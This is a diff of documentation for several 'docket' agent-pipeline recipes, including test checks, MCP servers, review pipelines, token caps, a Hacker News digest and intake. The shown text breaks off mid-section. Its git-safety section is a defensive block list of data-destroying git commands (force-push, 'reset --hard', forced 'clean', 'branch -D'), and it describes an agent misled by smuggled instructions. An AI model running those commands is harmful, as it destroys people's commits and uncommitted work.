@@ -57,55 +57,65 @@ docket init --recipe anti-tautology
 docket pod update anti-tautology
 ```
 
-**Practice:** a test is only evidence if it can fail. A test that already passes on the code from
-before the task does not test the task.
+### What it is for
 
-**What docket's gates make structural:** after the Implementer's verify gate, `check-tests-fail-on-base`
-is a `run` command step. It reads `DOCKET_BASE_COMMIT` and `DOCKET_HEAD_COMMIT` (set for command
-steps), lists test files added or modified between them, creates a disposable detached worktree
-at the base commit, copies those files in as committed at the head, and runs them there. If they
-pass (or collect no tests) on the base, the step fails and so does the task. If they fail on the
-base, the step passes. If no test file changed, it passes with a message. The worktree is always
-removed afterwards. Any failure on the base counts, including an import error for code the task
-adds.
+A test is evidence only if it can fail. A test that already passes on the code from before the
+task does not test the task. This recipe fails a task whose new or changed tests pass on its base
+commit.
 
-### Apply it
+### What it adds
+
+- `pipeline.yaml`, bound as the pod's pipeline: `plan` (Lead) -> `build` (Implementer, gated on its
+  verify command) -> `check-tests-fail-on-base`, a command step.
+- The command step reads `DOCKET_BASE_COMMIT` and `DOCKET_HEAD_COMMIT`, lists the test files added
+  or modified between them, checks the base commit out in a disposable detached worktree, copies
+  those files in as they are at the head, and runs them there.
+  - If they pass on the base, or collect no tests, the step fails and so does the task.
+  - If they fail on the base, the step passes. Any failure counts, including an import error for
+    code the task adds.
+  - If no test file changed, the step passes with a message.
+  - The worktree is always removed afterwards.
+- No member, role or policy.
+
+### How to use it
 
 ```bash
-docket init --recipe anti-tautology          # a new pod
-docket pod update anti-tautology    # onto an existing pod
+docket init --recipe anti-tautology    # a new pod for the current repository
+docket pod update anti-tautology       # onto an existing pod
 ```
 
-### Commands the step runs
+`docket pod update` checks every document before it writes anything and is safe to run again;
+`--dry-run` shows the plan without writing.
 
 The step's command is a single `python3 -c '...'`. docket classifies only that line: `python3` is
-on the curated allowlist and the script avoids `${`, `$(`, backticks, `eval ` and `exec `, so the
-verdict is `allow` and no `allowCommands` entry is needed. The script itself then runs, as
-subprocesses that the classifier never sees: `git diff --name-only --diff-filter=AM`,
-`git worktree add --detach`, `git show <head>:<file>`, `git worktree remove --force`, and the test
-runner (default `python3 -m pytest -q <files>`).
+on the curated allowlist and the script contains no `${`, `$(`, backtick, `eval` or `exec`, so
+the step runs without an `allowCommands` entry. The script then starts its own subprocesses,
+which the classifier does not see: `git diff --name-only --diff-filter=AM`,
+`git worktree add --detach`, `git show <head>:<file>`, `git worktree remove --force` and the test
+runner.
 
-### Customise
+The step declares two settings under its own `env:`:
 
-The step declares two overridable names under its own `env:`, set to the defaults below. A pod
-overrides them by editing the step: `docket pod export <dir>`, change the `env:` values in
-`<dir>/pipeline.yaml`, then `docket pod update <dir>`.
+- `ANTI_TAUTOLOGY_GLOB`: comma-separated file-name globs, default `test_*.py,*_test.py`.
+- `ANTI_TAUTOLOGY_RUNNER`: the runner command, default `python3 -m pytest -q`.
 
-- `ANTI_TAUTOLOGY_GLOB` -- comma-separated file-name globs, default `test_*.py,*_test.py`
-- `ANTI_TAUTOLOGY_RUNNER` -- the runner command, default `python3 -m pytest -q`
+To change them, run `docket pod export <dir>`, edit the `env:` values in `<dir>/pipeline.yaml`,
+then run `docket pod update <dir>`. For anything else, edit the script in the same file.
 
-For anything else, edit the script in `pipeline.yaml`.
-
-### Limits
-
-Only files are compared, not individual test functions: a changed file that mixes a new failing
-test with old passing ones passes the check only if the file as a whole fails on the base.
-
-### Undo
+To undo:
 
 ```bash
 docket pod unset pipeline
 ```
+
+### What it does not do
+
+- It reads the runner's exit code for one run over all the changed files, not each test: one test
+  that fails on the base is enough for the step to pass, even if other new tests in the same run
+  already passed.
+- It needs the build step's work committed: with no base or head commit, the step fails.
+- It replaces the pod's pipeline. To combine it with another pipeline recipe, copy the
+  `check-tests-fail-on-base` step into that pipeline.
 
 ## code-intel
 
@@ -118,48 +128,60 @@ docket init --recipe code-intel
 docket pod update code-intel
 ```
 
-Two pod-scoped MCP servers that let an agent search code by syntax tree and ask a language
-server about symbols. No roles, no pipeline, no members; `docket pod update code-intel`
-installs the two server declarations for that pod only (the `mcp-server` items), and nothing
-runs until a turn loads them. Applying never installs the binaries below.
+### What it is for
+
+Lets an agent search code by syntax tree and ask a language server about symbols, through two
+read-only MCP servers declared for one pod.
+
+### What it adds
+
+Two pod-scoped MCP server documents under `mcp-servers/`, and nothing else: no member, role,
+pipeline or policy.
 
 | Server | Gives the agent | Declared | Needs on PATH |
 | --- | --- | --- | --- |
-| `ast-grep` | `find_code`, `find_code_by_rule`, `dump_syntax_tree`, `test_match_code_rule` | `access: read`; the server exposes exactly these four search tools and no write or rewrite tool | `uvx` and `ast-grep` |
-| `language-intel` | `definition`, `references`, `diagnostics`, `hover` | `access: read` with `tools:` restricted to those four, because the same server also offers `edit_file` and `rename_symbol`, which are never registered | `mcp-language-server` and `pyright-langserver` |
+| `ast-grep` | `find_code`, `find_code_by_rule`, `dump_syntax_tree`, `test_match_code_rule` | `access: read`; the server has these four search tools and no write or rewrite tool | `uvx` and `ast-grep` |
+| `language-intel` | `definition`, `references`, `diagnostics`, `hover` | `access: read` with `tools:` limited to those four; the server's `edit_file` and `rename_symbol` are never registered | `mcp-language-server` and `pyright-langserver` |
 
-### Verified on 2026-10-04
+- `ast-grep` is the ast-grep project's own server
+  ([ast-grep-mcp](https://github.com/ast-grep/ast-grep-mcp)), run with `uvx` from its git
+  repository and pinned to one commit in `mcp-servers/ast-grep.yaml`. Moving the pin is an edit to
+  that file, never a floating ref. The `ast-grep` binary it calls comes from npm
+  `@ast-grep/cli`.
+- `language-intel` is [mcp-language-server](https://github.com/isaacphi/mcp-language-server)
+  (`go install github.com/isaacphi/mcp-language-server@latest`) driving `pyright-langserver`, which
+  npm `pyright` installs.
 
-- `ast-grep`: the ast-grep project's own server, https://github.com/ast-grep/ast-grep-mcp
-  (README: `uvx --from git+https://github.com/ast-grep/ast-grep-mcp ast-grep-server`; its
-  `main.py` registers exactly four `@mcp.tool()` functions, none writing). The `ast-grep`
-  binary it shells out to is npm `@ast-grep/cli` 0.45.3 (`npm view` checked). The server is not
-  on PyPI under that name, so it runs from the git URL, pinned to commit
-  `149e20d47bb7125fb0c1451feea2f48a98742034` (the `HEAD` of 2026-10-12, which still registers the
-  four read tools and the `ast-grep-server` script). Moving the pin is a reviewed edit to
-  `mcp-servers/ast-grep.yaml`, never a floating ref.
-- `language-intel`: https://github.com/isaacphi/mcp-language-server (Go; install with
-  `go install github.com/isaacphi/mcp-language-server@latest`; tool names read from its
-  `tools.go`: `edit_file`, `definition`, `references`, `diagnostics`, `hover`,
-  `rename_symbol`). The language server it drives is npm `pyright` 1.1.414, which ships the
-  `pyright-langserver` binary (`npm view pyright bin` checked).
+### How to use it
 
-Neither server was executed here; the checks are package metadata and source reads.
+Install the binaries first; applying the recipe installs none of them.
 
-### Isolation
+```bash
+docket init --recipe code-intel    # a new pod for the current repository
+docket pod update code-intel       # onto an existing pod
+```
 
-With isolation on, a turn starts stdio servers in the same jail as `bash`, and no server can opt out. If a server
-cannot start there (for example `uvx` needing a writable cache), the turn reports it; fix the
-server's launch command or cache location rather than leaving the jail.
+`docket pod update` stores both servers in `~/.docket/config/pods/<project>/mcp-servers.json`, for
+that pod only. It checks every document before it writes anything and is safe to run again;
+`--dry-run` shows the plan without writing. Nothing runs until a turn loads the servers. They are
+selected like any other server, through the pod's `mcpServers` setting.
 
-### Make it yours
+With isolation on, a turn starts stdio servers in the same jail as `bash`, and no server can opt
+out. If a server cannot start there (for example `uvx` needing a writable cache), the turn reports
+it; change the server's launch command or cache location rather than turning the jail off.
 
-`language-intel` is wired for Python. For another language change `--lsp` and its arguments
-(the server's README lists gopls, rust-analyzer, typescript-language-server and clangd).
-`--workspace .` resolves against the server process's working directory; set an absolute path if
-the turn does not start in the codebase. Servers are stored pod-scoped in `config/pods/<project>/mcp-servers.json`
-and are selected like any other through the pod's `mcpServers` setting (global servers and this
-pod's own).
+`language-intel` is set up for Python. For another language, change `--lsp` and its arguments in
+`mcp-servers/language-intel.yaml` (the server's README lists gopls, rust-analyzer,
+typescript-language-server and clangd). `--workspace .` resolves against the server process's
+working directory; set an absolute path if the turn does not start in the codebase.
+
+To undo, delete the two entries from `~/.docket/config/pods/<project>/mcp-servers.json`.
+
+### What it does not do
+
+- It does not install `uvx`, `ast-grep`, `mcp-language-server` or `pyright`.
+- docket does not read what a server's tool does: `access: read` is the recipe's declaration,
+  backed by the tool lists in the servers' source, not by a check docket makes.
 
 ## cross-family-review
 
@@ -172,44 +194,53 @@ docket init --recipe cross-family-review
 docket pod update cross-family-review
 ```
 
-**Practice:** a reviewer from another provider family.
+### What it is for
 
-**Source idea:** a reviewer from the same model family tends to share the implementer's blind
-spots. Here the Implementer runs on Anthropic and the Reviewer on OpenAI.
+A reviewer from the same model family tends to share the implementer's blind spots. This recipe
+has the Implementer build on an Anthropic model and the Reviewer judge on an OpenAI model.
 
-**What docket's gates make structural:** `model: anthropic/claude-sonnet-4-6` on `build` and
-`model: openai/gpt-4.1-mini` on `review` pin the two families, whatever the pod's default or any
-`docket setup model set` pin.
-The Reviewer's APPROVE/REQUEST-CHANGES verdict is a bounded rework edge: a REQUEST-CHANGES
-sends the task back to the Implementer (limited to one cycle) before the task is done.
+### What it adds
 
-### Apply it
+- `pipeline.yaml`, bound as the pod's pipeline: `build` (Implementer on
+  `anthropic/claude-sonnet-4-6`, gated on its verify command) -> `review` (Reviewer on
+  `openai/gpt-4.1-mini`). The `model:` on each step wins over the pod's default and over any
+  `docket setup model set` pin.
+- The Reviewer's verdict is the last gate: `APPROVE` ends the task, `REQUEST-CHANGES` sends it back
+  to `build` once.
+- One member, `reviewer`, added if the pod has none.
 
-For a new pod, or onto one that already has its `lead` and `implementer`:
+### How to use it
+
+Both providers must be reachable before a task runs. `--no-preset` registers a provider without
+changing the model of every role:
 
 ```bash
-docket init --recipe cross-family-review          # a new pod for the current repository
-docket pod update cross-family-review    # onto an existing pod
+docket setup provider add anthropic --no-preset
+docket setup provider add openai --no-preset
 ```
 
-Set both providers' credentials first: `ANTHROPIC_API_KEY` and `OPENAI_API_KEY`, as
-environment variables or in `secrets.json`.
+`ANTHROPIC_API_KEY` and `OPENAI_API_KEY` in the environment also work.
 
-`pod.yaml` names the one member this recipe adds (`reviewer`); `apply` validates the roster
-and pipeline before writing anything, and is safe to run again (a second run plans every item
-`skip`). `--dry-run` prints the plan without writing.
+```bash
+docket init --recipe cross-family-review    # a new pod for the current repository
+docket pod update cross-family-review       # onto an existing pod
+```
 
-### Files
+`docket pod update` checks the roster and the pipeline before it writes anything and is safe to
+run again; `--dry-run` shows the plan without writing.
 
-- `pod.yaml` — what `apply` reads: `kind: pod`, `name: cross-family-review`, `members: [reviewer]`, `description`.
-- `pipeline.yaml` — `build` (Implementer, `model: anthropic/claude-sonnet-4-6`, gated on its own verify command) -> `review` (Reviewer, `model: openai/gpt-4.1-mini`, APPROVE/REQUEST-CHANGES verdict, rework -> build, maxCycles 1).
-
-### Undo
+To undo (remove the Reviewer only if this recipe added it):
 
 ```bash
 docket pod unset pipeline
 docket pod remove <project>-reviewer
 ```
+
+### What it does not do
+
+- It does not choose the models for you: change the two `model:` lines in `pipeline.yaml` to use
+  other families.
+- It has no planning step: the task goes straight to the Implementer.
 
 ## explore-then-edit
 
@@ -222,40 +253,42 @@ docket init --recipe explore-then-edit
 docket pod update explore-then-edit
 ```
 
-Researcher -> Implementer -> Reviewer. The Researcher runs on the cheap model class
-(`model: cheap` on its step, overriding the `researcher` archetype's `strong`) and
-maps the code the task touches. The Implementer edits with that map as its handoff, and the
-Reviewer's APPROVE/REQUEST-CHANGES verdict is the last gate, with one rework cycle back to the
-Implementer.
+### What it is for
 
-### Apply it
+Map the code before changing it. A Researcher on the cheap model class finds the code the task
+touches, so the Implementer starts from a map instead of searching on its own turn.
 
-For a new pod, or onto one that already exists:
+### What it adds
+
+- `pipeline.yaml`, bound as the pod's pipeline: `explore` (Researcher, `model: cheap`, which
+  overrides the `researcher` archetype's `strong` for this step only) -> `build` (Implementer, with
+  the Researcher's findings as its handoff) -> `review` (Reviewer).
+- The Reviewer's verdict is the last gate: `APPROVE` ends the task, `REQUEST-CHANGES` sends it back
+  to `build` once.
+- Three members, `researcher`, `implementer` and `reviewer`, each added if the pod has none.
+
+### How to use it
 
 ```bash
-docket init --recipe explore-then-edit    # a new pod for the current directory
+docket init --recipe explore-then-edit    # a new pod for the current repository
 docket pod update explore-then-edit       # onto an existing pod
 ```
 
-`pod.yaml` names the three members this recipe adds: `researcher`, `implementer` and
-`reviewer`. `apply` validates the roster and `pipeline.yaml` before writing anything, and is
-safe to run again (a second run plans every item `skip`). `--dry-run` prints the plan without
-writing.
+`docket pod update` checks the roster and the pipeline before it writes anything and is safe to
+run again; `--dry-run` shows the plan without writing.
 
-### Files
-
-- `pod.yaml` - what `apply` reads: `members: [researcher, implementer, reviewer]`.
-- `pipeline.yaml` - `explore` (Researcher, `model: cheap`) -> `build` (Implementer) ->
-  `review` (Reviewer, APPROVE/REQUEST-CHANGES verdict, rework -> build, maxCycles 1).
-
-### Undo
+To undo (remove a member only if this recipe added it):
 
 ```bash
 docket pod unset pipeline
 docket pod remove <project>-researcher
-docket pod remove <project>-implementer
 docket pod remove <project>-reviewer
 ```
+
+### What it does not do
+
+- It has no planning step and no verify gate on `build`: the Reviewer's verdict is the only gate.
+- It does not split the mapping; for two Researchers working in parallel, see `parallel-explore`.
 
 ## frugal
 
@@ -268,41 +301,38 @@ docket init --recipe frugal
 docket pod update frugal
 ```
 
-**Practice:** token-bounded dispatch — a token cap plus cheap-tier planning and review.
+### What it is for
 
-**Source idea:** most planning and review turns don't need the strongest, most expensive model —
-reserve spend for the step that actually needs it (the Implementer) and cap the rest, the
-right-size-the-model-to-the-role practice model-routing setups use.
+Keep an ordinary build within a token cap. Planning and review run on the cheap model class, the
+strong class is kept for the Implementer, and the pod stops at a fixed number of tokens.
 
-**What docket's gates make structural:** `budgetTokens: 1000000` is enforced by dispatch's own budget
-gate — once the pod has counted that many tokens, the next task blocks and the pod pauses rather than silently running past the cap. The pipeline's own
-`on: {REQUEST-CHANGES: {goto: build, max: 1}}` bounds the Reviewer's rework edge. `model: cheap` on `plan` and `review` resolves
-against the live rank anchors for that hop only; it is never persisted to the Lead's or
-Reviewer's own model, so removing this pipeline restores their ordinary resolution.
+### What it adds
 
-### Apply it
+- Two pod settings:
+  - `budgetTokens: 1000000`. Before each hop docket compares the tokens the pod has counted with
+    the cap, and a hop runs under what is left. At the cap the task is blocked and the pod pauses:
+    no further task is claimed until `docket run --resume` or a new `budgetTokens`.
+  - `turnTimeoutS: 600`, the time limit of each agent turn.
+- `pipeline.yaml`, bound as the pod's pipeline: `plan` (Lead, `model: cheap`) -> `build`
+  (Implementer, gated on its verify command) -> `review` (Reviewer, `model: cheap`).
+  `model: cheap` applies to that step only; the Lead's and the Reviewer's own model are not
+  changed.
+- The Reviewer's verdict is the last gate: `APPROVE` ends the task, `REQUEST-CHANGES` sends it back
+  to `build` once.
+- One member, `reviewer`, added if the pod has none.
 
-For a new pod, or onto one that already has its `lead` and `implementer`:
+### How to use it
 
 ```bash
-docket init --recipe frugal          # a new pod for the current repository
-docket pod update frugal    # onto an existing pod
+docket init --recipe frugal    # a new pod for the current repository
+docket pod update frugal       # onto an existing pod
 ```
 
-`pod.yaml` names the one member this recipe adds (`reviewer`) and the two settings it writes
-(`budgetTokens`, `turnTimeoutS`); `apply` validates the roster, the settings and
-`pipeline.yaml` before writing anything, and is safe to run again (a second run plans every item
-`skip`). `--dry-run` prints the plan without writing.
+`docket pod update` checks the roster, the settings and the pipeline before it writes anything and
+is safe to run again; `--dry-run` shows the plan without writing. `docket status` shows the tokens
+counted and `docket pod plan` shows the cap.
 
-### Files
-
-- `pod.yaml` — what `apply` reads: `kind: pod`, `name: frugal`, `members: [reviewer]`,
-  `settings: {budgetTokens: 1000000, turnTimeoutS: 600}`.
-- `pipeline.yaml` — `plan` (Lead, `model: cheap`) -> `build` (Implementer, gated on its own
-  verify command) -> `review` (Reviewer, `model: cheap`, APPROVE/REQUEST-CHANGES verdict, rework
-  -> build, maxCycles 1).
-
-### Undo
+To undo (remove the Reviewer only if this recipe added it):
 
 ```bash
 docket pod unset pipeline
@@ -310,6 +340,13 @@ docket pod unset budgetTokens
 docket pod unset turnTimeoutS
 docket pod remove <project>-reviewer
 ```
+
+### What it does not do
+
+- It counts tokens, not money: docket reports no price or cost.
+- The cap is for the whole pod, not one task; `docket task add --max-tokens` caps a single task.
+- It does not choose which model is cheap or strong; the pod's model policy does
+  (`docket setup model`).
 
 ## git-safety
 
@@ -322,62 +359,58 @@ docket init --recipe git-safety
 docket pod update git-safety
 ```
 
-A policy pack: two guardrail policies, no roles, no pipeline, no members. Applying it to a pod
-adds nothing to the roster and changes no dispatch step -- it only narrows what `bash` may do
-inside that pod's own turns.
+### What it is for
 
-**Threat model, in three sentences.** An agent under time pressure (or one following an
-adversarial instruction smuggled into its context) can lose real work with a single unattended
-git command -- a force-push overwrites another operator's commits, `git reset --hard`/`git clean
--f` discard uncommitted work with no undo, and `git branch -D`/`git checkout -- .` destroy a
-branch or working-tree edits outright. None of docket's exec allowlist or role denials stop
-these: `git` itself is allowlisted (security-gates.spec.md), so the classifier never sees the
-difference between `git status` and `git push --force`. This pack closes exactly that gap with
-structured predicates over the call itself (`tool: bash`, `matches`, `branch`) rather than free
-text, so it fires on the command regardless of which role or pipeline step issued it.
+Stop an agent from losing work with one git command. `git` is on the command classifier's
+allowlist, so the classifier treats `git status` and `git push --force` alike. An agent under
+pressure, or one following an instruction smuggled into its context, can force-push over someone's
+commits, discard uncommitted work with `git reset --hard` or `git clean -f`, or destroy a branch
+with `git branch -D`. This policy pack closes that gap with predicates over the `bash` call itself,
+whichever role or step makes it.
 
-### Apply it
+### What it adds
 
-```bash
-docket init --recipe git-safety          # a new pod for the current directory
-docket pod update git-safety    # onto an existing pod
-```
+Two guardrail policies, for every role, and nothing else: no member, role or pipeline.
 
-`apply` validates both policy files and plans them (`policy` items only -- there is no
-`pod.yaml` member to add), and is safe to run again (a second run plans every item `skip`).
-`--dry-run` prints the plan without writing.
+- `policies/git-safety-block-destructive.yaml` blocks force-push, `reset --hard`, a forced `clean`,
+  `branch -D`, `checkout -- .` and `config --global`.
+- `policies/git-safety-ask-protected-branch-push.yaml` asks a person before a `git push` that names
+  `main`, `master`, `production` or `prod`, or that runs while the worktree is on one of those
+  branches (the `branch` predicate reads the worktree's current branch, so a bare `git push` from
+  `main` asks too).
 
-### See it fire
+### How to use it
 
 ```bash
-docket pod update git-safety
-docket pod check "git push --force origin main" --role implementer
+docket init --recipe git-safety    # a new pod for the current repository
+docket pod update git-safety       # onto an existing pod
 ```
 
-The result names `git-safety-block-destructive` and blocks. A plain `git push origin main`
-(destination or current branch is protected) asks instead:
+`docket pod update` checks both policy files before it writes anything and is safe to run again;
+`--dry-run` shows the plan without writing.
+
+See it fire:
 
 ```bash
-docket pod check "git push origin main" --role implementer
+docket pod check "git push --force origin main" --role implementer    # blocks
+docket pod check "git push origin main" --role implementer            # asks
 ```
 
-### Files
+Each result names the policy that decided.
 
-- `pod.yaml` -- `kind: pod`, `name: git-safety`, `description`; no `members`, since a policy
-  pack changes no roster.
-- `policies/git-safety-block-destructive.yaml` -- `tool: bash` + `matches`; blocks force-push,
-  `reset --hard`, forced `clean`, forced branch delete, forced checkout, and a global config
-  edit, for every role.
-- `policies/git-safety-ask-protected-branch-push.yaml` -- `tool: bash` + `matches: git push` AND
-  (a destination-name match OR the structured `branch` predicate against `main`/`master`/
-  `production`/`prod`); asks for every role.
-
-### Undo
+To undo:
 
 ```bash
 rm ~/.docket/config/pods/<project>/policies/git-safety-block-destructive.yaml
 rm ~/.docket/config/pods/<project>/policies/git-safety-ask-protected-branch-push.yaml
 ```
+
+### What it does not do
+
+- It matches the text of `bash` commands. A script or interpreter that runs git for the agent
+  (`python3 -c ...`, a `make` target) is not seen.
+- It covers the tool calls docket dispatches for agents. A pipeline's own `run:` command step is
+  judged by the command classifier, not by these policies.
 
 ## hacker-news
 
@@ -390,68 +423,62 @@ docket init --recipe hacker-news
 docket pod update hacker-news
 ```
 
-A team that watches Hacker News, keeps a record of its most commented stories with a summary and
-the discussion of each, and reports on the last week and on everything it has recorded.
+### What it is for
 
-It runs on the `routine` blueprint (`docket init --blueprint routine`): Lead, Analyst, Writer and
-Reviewer on a working directory. The recipe adds no member and no role. The Analyst collects and
-summarises, the Writer writes the two report files and the Reviewer checks and cannot write.
+A team that watches Hacker News: it records the most commented stories with a summary and the
+discussion of each, and reports on the last week and on everything it has recorded. It runs on
+the `routine` blueprint (`docket init --blueprint routine`): Lead, Analyst, Writer and Reviewer on a
+working directory. The Analyst collects and summarises, the Writer writes the two report files,
+and the Reviewer checks and cannot write.
 
 ### What it adds
 
-- `services/hn.yaml` - the service `hn`, the public Hacker News search API at
+- `services/hn.yaml`: the service `hn`, the public Hacker News search API at
   `https://hn.algolia.com/api/v1` (no key, host `hn.algolia.com`). Two `GET` operations, both
   read: `svc__hn__search` (the front page, or the stories since a date) and `svc__hn__comments`
-  (the comments of one story). A service document cannot fix a query value, so each parameter is
+  (the comments of one story). A service document cannot fix a query value, so every parameter is
   optional and the pipeline's instructions name the exact values; `attributesToHighlight=none` and
   `attributesToRetrieve` keep a response to a few kilobytes, which a small local model needs.
-- `records/stories.yaml` - the set `stories`, keyed by the story's `id`: `title`, `url`, `points`,
-  `comments`, `captured` (the day the story was posted), `summary` and `discussion`. A story already
-  in the set is returned, not added again, so a second digest of the same page leaves one row each.
-  The row's `_at` says when docket captured it.
-- `pipelines/digest.yaml` - `docket task add "Digest the front page" --pipeline digest`. The Analyst
-  reads the front page and adds the five most commented stories, then reads each story's comments and
-  fills `summary` and `discussion` (what people agree on, dispute, and the notable objections). The
-  Reviewer lists the newest rows with `rec__query` and answers APPROVE or REQUEST-CHANGES, with one
-  rework.
-- `routines/weekly-report.yaml` - on Mondays at 08:00 UTC (set `tz` for another zone) the service
-  enqueues a task on the blueprint's own pipeline (compile -> draft -> review). The Analyst compiles
-  with `rec__query`; the Writer exports the last seven days into `report.md` with `rec__export`,
-  most commented first, with each story's summary and discussion, and writes `analysis.md` over
-  everything the set holds. The service must be running (`docket start`) for the routine
-  to fire; the same text can be run once by hand with `docket task add`.
+- `records/stories.yaml`: the set `stories`, keyed by the story's `id`, with `title`, `url`,
+  `points`, `comments`, `captured` (the day the story was posted), `summary` and `discussion`. A
+  story already in the set is returned, not added again, so a second digest of the same page
+  leaves one row per story. The row's `_at` says when docket captured it.
+- `pipelines/digest.yaml`: a named pipeline. The Analyst reads the front page and adds the five
+  most commented stories, then reads each story's comments and fills `summary` and `discussion`
+  (what people agree on, dispute, and the notable objections). The Reviewer lists the newest rows
+  with `rec__query` and answers `APPROVE` or `REQUEST-CHANGES`, with one rework.
+- `routines/weekly-report.yaml`: on Mondays at 08:00 UTC (set `tz` for another time zone) the
+  service queues a task on the blueprint's own pipeline (compile -> draft -> review). The Analyst
+  compiles with `rec__query`; the Writer exports the stories captured in the last seven days into
+  `report.md` with `rec__export`, most commented first, with each story's summary and discussion,
+  and writes `analysis.md` over everything the set holds.
+- No member and no role: the blueprint has them.
 
-### Apply it
+### How to use it
 
 ```bash
-docket init --blueprint routine         # a new pod on a working directory
-docket pod update hacker-news           # adds the service, the set, the pipeline and the routine
+docket init --blueprint routine                          # a new pod on the current directory
+docket pod update hacker-news                            # adds the service, the set, the pipeline and the routine
 docket task add "Digest the front page" --pipeline digest
 docket run
-docket pod records stories              # the rows
+docket pod records stories                               # the rows
 ```
 
-`apply` validates every document before writing anything, and is safe to run again (a second run
-plans every item `skip`). `--dry-run` prints the plan without writing.
+`docket pod update` checks every document before it writes anything and is safe to run again;
+`--dry-run` shows the plan without writing. The routine fires only while the service is running
+(`docket start`); the same report can be run once by hand with `docket task add`.
 
-### Limits
+To undo, delete `routines/weekly-report.yaml`, `pipelines/digest.yaml` and `services/hn.yaml`
+from `~/.docket/config/pods/<project>/`. The rows stay in the pod's `records.sqlite`.
 
-- The digest reads titles, points and the comments the API returns (4 per story); it does not open
-  the linked article, so a summary rests on the title and on what the commenters explain.
-- The service is reached by docket's own process, not the jail, and only on `hn.algolia.com`.
-- The Hacker News search API is public and rate limited; a digest makes about six calls (one search and one comments call per story).
+### What it does not do
 
-### Files
-
-- `pod.yaml` - what `apply` reads: a name and a description; no `members`.
-- `services/hn.yaml`, `records/stories.yaml`, `pipelines/digest.yaml`, `routines/weekly-report.yaml` -
-  described above.
-
-### Undo
-
-The rows stay in `records.sqlite` under the pod's directory in `DOCKET_HOME`. To stop the schedule
-and the pipeline, delete `routines/weekly-report.yaml` and `pipelines/digest.yaml` from the pod's
-`config/` directory; delete `services/hn.yaml` there to remove the service.
+- It does not open the linked article: a summary rests on the title and on the comments the API
+  returns (four per story).
+- The service is reached by docket's own process, not from the jail, and only on
+  `hn.algolia.com`.
+- The search API is public and rate limited; a digest makes about six calls (one search, and one
+  comments call per story).
 
 ## intake
 
@@ -464,52 +491,54 @@ docket init --recipe intake
 docket pod update intake
 ```
 
-**Practice:** structured intake / requirements triage before implementation starts.
+### What it is for
 
-**Source idea:** an operator who assigns work and walks away benefits most when the Lead
-reasons about the task *before* handing it to the Implementer -- naming what "done" means,
-what it needs, and what it doesn't know yet -- rather than guessing silently or blocking on
-every risky action.
+Structured intake before implementation. The Lead reasons about the task before handing it on:
+what "done" means, what the task needs and what is still unknown. A task that cannot start is
+stopped or turned into a question before an Implementer turn is spent on it.
 
-**What docket's gates make structural:** the Lead's first hop ends in exactly one marker.
-`READY` only reaches the Implementer after `_check_brief_resources` confirms every
-`secret:`/`path:`/`verify` resource the brief named is actually present -- a missing one
-blocks the task (`blockedReason: resources`, `AUTH_REQUIRED` in the A2A view) instead of
-letting the Implementer discover it mid-turn. `NEEDS-INPUT` turns the brief's own
-`questions` into a real operator question (one property per question, not a single
-free-text box) and returns to the Lead once they're answered. `REJECT` fails the task
-immediately (`failureKind: rejected`, `REJECTED` in the A2A view) instead of consuming an
-Implementer turn on a task the Lead has already decided not to attempt. The brief is
-optional: a reply with no parseable brief but a `READY` marker still advances exactly as
-before this recipe existed.
+### What it adds
 
-### Apply it
+- `pipeline.yaml`, bound as the pod's pipeline:
+  - `lead`: the Lead writes a typed brief (objective, acceptance, resources, open questions) as a
+    JSON block and ends with exactly one marker.
+    - `READY` goes to `build`, after docket checks that every `secret:`, `path:` and `verify`
+      resource the brief names is present. A missing one blocks the task (`blockedReason:
+      resources`, `AUTH_REQUIRED` in the A2A view) instead of letting the Implementer find out
+      mid-turn.
+    - `NEEDS-INPUT` goes to `ask`.
+    - `REJECT` fails the task at once (`failureKind: rejected`, `REJECTED` in the A2A view).
+  - `ask`: turns the brief's `questions` into an operator question, one field per question. The
+    answer, or a decline, goes back to `lead`, at most three times.
+  - `build`: the Implementer, gated on its verify command.
+  - `review`: the Reviewer's verdict is the last gate; `REQUEST-CHANGES` sends the task back to
+    `build` once.
+- One member, `reviewer`, added if the pod has none.
 
-For a new pod, or onto one that already has its `lead` and `implementer`:
+### How to use it
 
 ```bash
-docket init --recipe intake          # a new pod for the current repository
-docket pod update intake    # onto an existing pod
+docket init --recipe intake    # a new pod for the current repository
+docket pod update intake       # onto an existing pod
 ```
 
-`pod.yaml` names the one member this recipe adds beyond the lean pod (`reviewer`); `apply`
-validates the roster and `pipeline.yaml` before writing anything, and is safe to run again
-(a second run plans every item `skip`). `--dry-run` prints the plan without writing.
+`docket pod update` checks the roster and the pipeline before it writes anything and is safe to
+run again; `--dry-run` shows the plan without writing.
 
-### Files
+A question from `ask` appears in `docket inbox`; answer it with `docket task answer <ref>`.
 
-- `pod.yaml` -- what `apply` reads: `kind: pod`, `name: intake`, `members: [reviewer]`.
-- `pipeline.yaml` -- `lead` (writes a typed brief, `READY`/`NEEDS-INPUT`/`REJECT`) ->
-  `ask` (an operator-input step, only reached on `NEEDS-INPUT`, loops back to `lead` once
-  answered, capped) -> `build` (Implementer, gated on its own verify command) -> `review`
-  (Reviewer, APPROVE/REQUEST-CHANGES verdict, rework -> build, maxCycles 1).
-
-### Undo
+To undo (remove the Reviewer only if this recipe added it):
 
 ```bash
 docket pod unset pipeline
 docket pod remove <project>-reviewer
 ```
+
+### What it does not do
+
+- The brief is optional: a reply with no brief that ends in `READY` goes to `build` with no
+  resource check.
+- The resource check confirms that a named resource exists, not that it works.
 
 ## mutation
 
@@ -522,57 +551,69 @@ docket init --recipe mutation
 docket pod update mutation
 ```
 
-**Practice:** mutation testing -- a test suite is only as good as the share of deliberate bugs it
-catches.
+### What it is for
 
-**Tool:** [mutmut](https://pypi.org/project/mutmut/) 3.x, which **must be installed** where
-docket runs (`pip install mutmut`). If it is not on `PATH` the step fails with that message; it
-never silently passes.
+Mutation testing: a test suite is only as good as the share of deliberate bugs it catches. This
+recipe fails a task when the tests do not kill enough mutants of the source files the task
+changed. It uses [mutmut](https://pypi.org/project/mutmut/) 3.x and works on Python only.
 
-**What docket's gates make structural:** after the Implementer's verify gate, `check-mutation-score`
-is a `run` command step. It reads `DOCKET_BASE_COMMIT` and `DOCKET_HEAD_COMMIT`, lists the Python
-source files added or modified between them (test files and `__init__.py` are excluded), runs
-`mutmut run <module>.*` for those modules, reads `mutants/mutmut-cicd-stats.json` from
-`mutmut export-cicd-stats`, and fails the task when killed / (killed + survived + timeout +
-suspicious + no_tests + segfault) is below the threshold (80 percent by default). No changed source
-file, or no mutants produced, passes with a message. The `mutants/` directory is removed afterwards
-unless it already existed.
+### What it adds
 
-### Apply it
+- `pipeline.yaml`, bound as the pod's pipeline: `plan` (Lead) -> `build` (Implementer, gated on its
